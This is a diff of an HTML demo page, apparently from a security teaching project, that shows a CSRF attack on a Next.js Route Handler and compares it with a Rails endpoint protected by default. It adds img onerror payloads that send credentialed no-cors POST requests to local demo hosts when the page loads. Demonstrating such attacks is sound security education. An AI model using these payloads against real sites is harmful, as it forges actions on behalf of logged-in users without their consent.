@@ -19,21 +19,55 @@
 
 <p>
   This demonstrates a CSRF attack on a Next.js Route Handler when CSRF protection measures have not been implemented.
-  If these conditions are met, simply loading this page will send an unintended request to the vulnerable Route Handler.
-  In this case, an unintended Post will be created. (See https://next.app.localhost/token_auth_redis/server_components/posts)
+  Simply loading this page will send an unintended request to the vulnerable Route Handler
+  when an image request is sent to "invalid-image-one". This will create an unintended Post.
+</p>
+
+<p>Visit <a href="https://next.app.localhost/token_auth_redis/server_components/posts">Posts List</a>
+  to confirm that the unintended request for a new post was created.
+</p>
+<p>
+  The conditions for this attack are described below.
 </p>
 <ul>
+  <li>The user is currently logged into the "Server-Held Token Proxy" segment.</li>
   <li>The "Evil" site is on a subdomain of the targeted site. For example, this may be a sibling site that has been
     compromised.
   </li>
-  <li>The user is currently logged into the "Server-Held Token Proxy" segment.</li>
-  <li>The target Route Handler accepts regular HTML form requests sent via the POST method.</li>
+  <li>The request can be sent as a <a
+          href="https://developer.mozilla.org/en-US/docs/Web/HTTP/Guides/CORS#simple_requests">simple request</a> and
+    will therefore not trigger CORS preflight request.
+  </li>
+  <li>The Next.js Route Handler has not implemented sufficient CSRF protection (e.g. token-based or origin-based CSRF
+    protection).
+  </li>
 </ul>
-<img src="invalid" onerror='(() => {
-    const formData = new FormData()
-    formData.set("title", "Created by a Fetch CSRF Attack")
-    formData.set("body", "The vulnerable Next.js Route Handler authenticated this request through Redis.")
+
+<!-- CSRF attack targeting Next.js Server-Held Token Proxy Route Handler. -->
+<img src="invalid-image-one" onerror='(() => {
     fetch("https://next.app.localhost/token_auth_redis/api/posts", {
+      credentials: "include",
+      method: "POST",
+      mode: "no-cors",
+      body: JSON.stringify({
+        title: "Created by a Fetch CSRF Attack on Next.js Route Handler",
+        body: "The vulnerable Next.js Route Handler authenticated this request."
+      }),
+    })
+  }
+)()'>
+
+<p>
+  This page also includes a direct CSRF attack on the Rails server for comparison.
+  Since Rails provides comprehensive CSRF protection by default, this will fail.
+</p>
+
+<!-- CSRF attack targeting Rails ERB. -->
+<img src="invalid-image-two" onerror='(() => {
+    const formData = new FormData()
+    formData.set("title", "Created by a Fetch CSRF Attack on Rails /posts")
+    formData.set("body", "Rails /posts has CSRF protection enabled.")
+    fetch("https://rails.app.localhost/posts", {
       credentials: "include",
       method: "POST",
       mode: "no-cors",
